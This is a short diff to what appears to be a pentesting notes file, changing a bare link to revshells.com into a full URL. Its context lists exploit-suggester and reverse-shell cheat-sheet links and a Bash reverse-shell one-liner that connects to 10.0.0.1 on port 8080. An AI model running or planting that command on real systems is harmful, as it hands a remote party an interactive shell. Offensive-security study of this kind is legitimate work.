@@ -6,7 +6,7 @@ https://github.com/mzet-/linux-exploit-suggester
 # Reverse shell
 [Reverse Shell](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
 https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md#powershell
-revshells.com
+https://revshells.com
 
 ## Bash
 bash -i >& /dev/tcp/10.0.0.1/8080 0>&1
